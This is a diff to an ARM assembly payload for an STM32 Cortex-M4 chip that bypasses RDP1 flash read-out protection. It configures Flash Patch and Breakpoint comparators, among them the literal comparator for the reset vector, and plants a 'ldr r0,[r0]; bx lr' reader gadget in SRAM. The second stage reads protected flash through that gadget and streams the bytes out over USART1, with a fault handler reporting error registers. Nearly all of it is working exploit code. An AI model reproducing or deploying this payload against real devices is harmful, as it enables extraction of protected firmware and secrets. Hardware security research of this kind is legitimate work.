@@ -54,6 +54,17 @@ stage1_start:
     ldr r0, =stage2_start + 1
     ldr r1, =0x20000020
     str r0, [r1]
+    /* Also write stage2 ptr to the COMP6 remap slot 0x20000038 (= REMAP base
+     * 0x20000020 + comparator 6 * 4). Needed for the M4 literal comparator. */
+    ldr r1, =0x20000038
+    str r0, [r1]
+    /* Reader-trick gadget into COMP1 remap slot 0x20000024: `ldr r0,[r0]; bx lr`
+     * = 0x6800,0x4770 -> LE word 0x47706800. COMP1 (below) matches a flash
+     * instruction fetch at 0x08000100; `blx 0x08000101` runs this reader with PC
+     * in flash range so the RDP1 flash controller permits the data read. */
+    ldr r0, =0x47706800
+    ldr r1, =0x20000024
+    str r0, [r1]
 
     /* Configure FPB — COMP0 reset-vector remap ONLY (matches Joe Grand's
      * proven stm32-payload: only FP_CTRL/FP_REMAP/FP_COMP0 are set). The reader
@@ -69,88 +80,145 @@ stage1_start:
     str r1, [r0, #4]
     movs r1, #0x05         /* FP_COMP0: ENABLE + match addr 0x04 (reset vector) */
     str r1, [r0, #8]
-    movs r1, #0            /* FP_COMP1: DISABLED (no reader trick) */
+    ldr r1, =0x00000101    /* FP_COMP1: ENABLE + match alias 0x00000100 (FPB range!) */
     str r1, [r0, #0x0C]
+    /* FP_COMP6 (FPB base + 0x20): Cortex-M4 literal comparator, ENABLE + match
+     * addr 0x04. The M4 fetches the reset vector as a DCode DATA access, which
+     * only the literal comparators (COMP6/COMP7) match — COMP0 (instruction)
+     * alone does NOT catch it, so the redirect never fired at RDP1. */
+    movs r1, #0x05         /* FP_COMP6: ENABLE + match addr 0x04 (literal) */
+    str r1, [r0, #0x20]
 
     /* Infinite loop — wait for host to switch BOOT0 and pulse nRST */
 stage1_wait:
     b stage1_wait
 
-/* ========== STAGE 2: Flash Dump via UART (runs after nRST, FPB active) ===== */
+/* ========== STAGE 2: LD2 on, FPB re-arm, USART1 "RDP1" forever =========== */
 .align 2
 stage2_start:
     ldr sp, =0x20005000
-
-    /* Enable GPIOA clock: RCC_AHB1ENR |= (1<<0) */
-    ldr r0, =0x40023830    /* RCC_AHB1ENR */
-    ldr r1, [r0]
-    orrs r1, r1, #1        /* GPIOAEN */
+    /* FIRST: disable interrupts and point VTOR at SRAM. An enabled IRQ firing
+     * while VTOR=0 (flash, erased at RDP1) vectors to 0xFFFFFFFF -> PC 0xFFFFFFFE
+     * (the "hang"). CPSID i + VTOR=SRAM removes that. */
+    cpsid i
+    ldr r0, =0xE000ED08
+    ldr r1, =0x20000000
     str r1, [r0]
+    /* progress marker 1: entered stage2 */
+    ldr r7, =0x20007F10
+    movs r0, #1
+    str r0, [r7]
 
-    /* Enable USART1 clock: RCC_APB2ENR |= (1<<4) */
-    ldr r0, =0x40023844    /* RCC_APB2ENR */
-    ldr r1, [r0]
-    orr r1, r1, #0x10      /* USART1EN */
+    /* Re-arm FPB (lolwheel does this in stage2) so the remap is definitely live. */
+    ldr r0, =0xE0002000
+    movs r1, #3
+    movs r2, #0x20
+    movs r3, #0x05
+    stm r0!, {r1, r2, r3}          /* FP_CTRL, FP_REMAP, FP_COMP0 */
+
+    /* Install HardFault -> fault_h in the SRAM vector table, VTOR->SRAM, IRQs on. */
+    ldr r0, =fault_h + 1
+    ldr r1, =0x2000000C
+    str r0, [r1]
+    ldr r0, =0xE000ED08
+    ldr r1, =0x20000000
     str r1, [r0]
+    cpsie if
+    movs r0, #2            /* mark 2: FPB rearm + VTOR done */
+    str r0, [r7]
 
-    ldr r2, =50000
-1:  subs r2, #1
+    /* GPIOA clock */
+    ldr r0, =0x40023830
+    ldr r1, [r0]
+    orrs r1, r1, #1
+    str r1, [r0]
+    /* USART1 clock */
+    ldr r0, =0x40023844
+    ldr r1, [r0]
+    orr r1, r1, #0x10
+    str r1, [r0]
+    movs r3, #2000
+1:  subs r3, #1
     bne 1b
-
-    /* PA9 -> AF mode: GPIOA_MODER[19:18] = 0b10 */
-    ldr r0, =0x40020000    /* GPIOA_MODER */
+    /* PA5 output (LD2); PA9 AF */
+    ldr r0, =0x40020000
     ldr r1, [r0]
+    bic r1, r1, #(0x3 << 10)
+    orr r1, r1, #(0x1 << 10)
     bic r1, r1, #(0x3 << 18)
     orr r1, r1, #(0x2 << 18)
     str r1, [r0]
-
-    /* PA9 -> AF7 (USART1): GPIOA_AFRH[7:4] = 7 (pin9 is in AFRH) */
-    ldr r0, =0x40020024    /* GPIOA_AFRH */
+    ldr r0, =0x40020024
     ldr r1, [r0]
     bic r1, r1, #(0xF << 4)
     orr r1, r1, #(0x7 << 4)
     str r1, [r0]
-
-    /* USART1: BRR = 0x8B (115200 @ 16MHz HSI) */
-    ldr r0, =0x40011008    /* USART1_BRR */
+    /* LD2 on */
+    ldr r0, =0x40020014
+    movs r1, #(1 << 5)
+    str r1, [r0]
+    movs r0, #3            /* mark 3: GPIO/LD2 done */
+    str r0, [r7]
+    /* USART1 8N1 115200 @16MHz (BRR=0x8B), UE|TE */
+    ldr r0, =0x40011008
     movs r1, #0x8B
     str r1, [r0]
-    ldr r0, =0x4001100C    /* USART1_CR1 */
-    movw r1, #0x2008       /* UE (bit13) + TE (bit3) */
+    ldr r0, =0x4001100C
+    movw r1, #0x2008
     str r1, [r0]
-
-    movs r2, #200
+    ldr r4, =0x40011000
+    movs r0, #4            /* mark 4: USART configured */
+    str r0, [r7]
+send_loop:
+    /* read one word from flash 0x08000000 and send its bytes; also blink LD2.
+     * Direct ldr (stage2 entered via FPB flash-boot redirect). */
+    ldr r0, =0x40020018    /* BSRR: LD2 on */
+    movs r1, #(1 << 5)
+    str r1, [r0]
+    ldr r5, =0x08000000
+    ldr r6, =0x00000101    /* FPB reader via ALIAS 0x100 (FPB matches 0x00000100) */
+    mov r0, r5
+    blx r6                 /* r0 = flash word via reader (PC in flash range) */
+    mov r0, r0
+    bl uart_send_byte      /* low byte */
+    ldr r2, =300000
 2:  subs r2, #1
     bne 2b
+    ldr r0, =0x40020018    /* LD2 off */
+    movs r1, #(1 << 21)
+    str r1, [r0]
+    /* send 0x42 marker */
+    movs r0, #0x42
+    bl uart_send_byte
+    ldr r2, =300000
+3:  subs r2, #1
+    bne 3b
+    b send_loop
 
-    ldr r4, =0x40011000    /* USART1 base */
-
-    /* Header "RDP1" */
-    movs r0, #0x52         /* 'R' */
+/* fault handler (reached only via HardFault vector) */
+fault_h:
+    /* Report fault over UART: 'F' 'A' 'U' 'L' then CFSR (4) + BFAR (4), little-endian,
+     * then spin. r4=USART1 base is already set. This shows up on the scope so we
+     * can read the fault cause in-band (no SWD, which resets the core). */
+    movs r0, #0x46         /* 'F' */
     bl uart_send_byte
-    movs r0, #0x44         /* 'D' */
+    movs r0, #0x41         /* 'A' */
     bl uart_send_byte
-    movs r0, #0x50         /* 'P' */
+    movs r0, #0x55         /* 'U' */
     bl uart_send_byte
-    movs r0, #0x31         /* '1' */
+    movs r0, #0x4C         /* 'L' */
     bl uart_send_byte
-
-    /* CPUID (4 bytes LE) */
-    ldr r5, =0xE000ED00
-    ldr r3, [r5]
+    ldr r6, =0xE000ED28    /* CFSR */
+    ldr r3, [r6]
     bl send_word
-
-    /* Dump flash via DIRECT read (matches Joe Grand's payload, which reads with a
-     * plain pointer deref). Because stage 2 was entered via the FPB reset-vector
-     * remap after a FLASH boot, the MCU "thinks it is executing from flash", so
-     * the flash controller permits a plain ldr even under RDP1 — no reader trick. */
-    ldr r5, =0x08000000    /* Flash address to read */
-dump_loop:
-    ldr r0, [r5]           /* direct read */
-    mov r3, r0
+    ldr r6, =0xE000ED38    /* BFAR */
+    ldr r3, [r6]
     bl send_word
-    adds r5, #4
-    b dump_loop
+    movs r0, #0x2E         /* '.' */
+    bl uart_send_byte
+fh_spin:
+    b fh_spin
+
 
 /* ========== Send word in r3 (4 bytes LE); clobbers r0-r2 ========== */
 send_word:
@@ -168,10 +236,13 @@ send_word:
 /* ========== UART helper (r4 = USART1 base) ========== */
 uart_send_byte:
     and r0, r0, #0xFF
+    ldr r2, =200000        /* bounded TXE wait: don't hang forever if TXE sticks */
 1:  ldr r1, [r4]          /* USART1_SR */
     tst r1, #0x80          /* TXE */
-    beq 1b
-    str r0, [r4, #4]      /* USART1_DR */
+    bne 2f
+    subs r2, #1
+    bne 1b
+2:  str r0, [r4, #4]      /* USART1_DR */
     bx lr
 
 .pool
